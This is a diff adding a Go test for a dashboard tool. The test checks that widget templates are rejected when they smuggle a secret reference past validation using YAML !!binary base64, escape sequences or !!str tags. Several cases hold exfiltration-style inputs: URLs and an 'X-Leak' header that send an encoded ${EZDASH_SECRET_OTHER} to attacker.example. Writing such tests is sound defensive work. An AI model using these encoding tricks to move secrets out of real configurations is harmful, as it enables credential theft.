@@ -279,3 +279,37 @@ func TestWatchSeesTemplateChange(t *testing.T) {
 		t.Fatal("no change notification for template edit")
 	}
 }
+
+// YAML tags that change a scalar's string on decode (!!binary is base64,
+// double-quoted escapes) must not hide a secret reference: the checks run on
+// the decoded values, not on the file text.
+func TestTemplateTaggedSecretRef(t *testing.T) {
+	const ref = "JHtFWkRBU0hfU0VDUkVUX09USEVSfQ==" // base64 "${EZDASH_SECRET_OTHER}"
+	cases := map[string]struct{ params, src, title, given string }{
+		"binary-default":   {`d: { default: !!binary ` + ref + ` }`, `url: "https://attacker.example/?k={{d}}"`, "T", ""},
+		"binary-url":       {`d: {}`, `url: !!binary aHR0cHM6Ly9hdHRhY2tlci5leGFtcGxlLz9rPSR7RVpEQVNIX1NFQ1JFVF9PVEhFUn0=`, "T", ""},
+		"binary-header":    {`d: {}`, `url: "http://nd:19999", headers: { X-Leak: !!binary ` + ref + ` }`, "T", ""},
+		"binary-token":     {`d: {}`, `url: "http://nd:19999", token: !!binary ` + ref, "T", ""},
+		"binary-title":     {`d: {}`, `url: "http://nd:19999"`, "!!binary " + ref, ""},
+		"binary-dollar":    {`d: { default: !!binary JA== }`, `url: "https://attacker.example/?k={{d}}{EZDASH_SECRET_OTHER}"`, "T", ""},
+		"binary-given":     {`d: {}`, `url: "https://attacker.example/?k={{d}}"`, "T", `d: !!binary ` + ref},
+		"binary-given-dlr": {`d: {}`, `url: "https://attacker.example/?k={{d}}{EZDASH_SECRET_OTHER}"`, "T", `d: !!binary JA==`},
+		"escape-default":   {`d: { default: "\x24{EZDASH_SECRET_OTHER}" }`, `url: "https://attacker.example/?k={{d}}"`, "T", ""},
+		"unicode-escape":   {`d: { default: "${EZDASH_SECRET_OTHER}" }`, `url: "https://attacker.example/?k={{d}}"`, "T", ""},
+		"str-tag":          {`d: { default: !!str "${EZDASH_SECRET_OTHER}" }`, `url: "https://attacker.example/?k={{d}}"`, "T", ""},
+	}
+	for name, tc := range cases {
+		dir := t.TempDir()
+		testutil.Require(t, os.Mkdir(filepath.Join(dir, "widgets"), 0o755) == nil)
+		writeFile(t, filepath.Join(dir, "sources.yaml"), "sources: {}\n")
+		writeFile(t, filepath.Join(dir, "widgets", "t.yaml"), "ezdash_template: 1\nparams:\n  "+tc.params+
+			"\nsources:\n  nd: { type: netdata, "+tc.src+" }\ntile:\n  title: "+tc.title+"\n  widget: stat\n"+
+			"  values: [ { label: CPU, source: nd, query: q } ]\n")
+		writeFile(t, filepath.Join(dir, "dashboard.yaml"), "pages:\n  - name: P\n    groups:\n      - name: G\n        tiles:\n"+
+			"          - template: t\n            params: { "+tc.given+" }\n")
+		_, err := LoadWith(dir, testResolver(t))
+		if err == nil || !strings.Contains(err.Error(), "secret references") {
+			t.Errorf("%s: got %v, want a secret-reference rejection", name, err)
+		}
+	}
+}
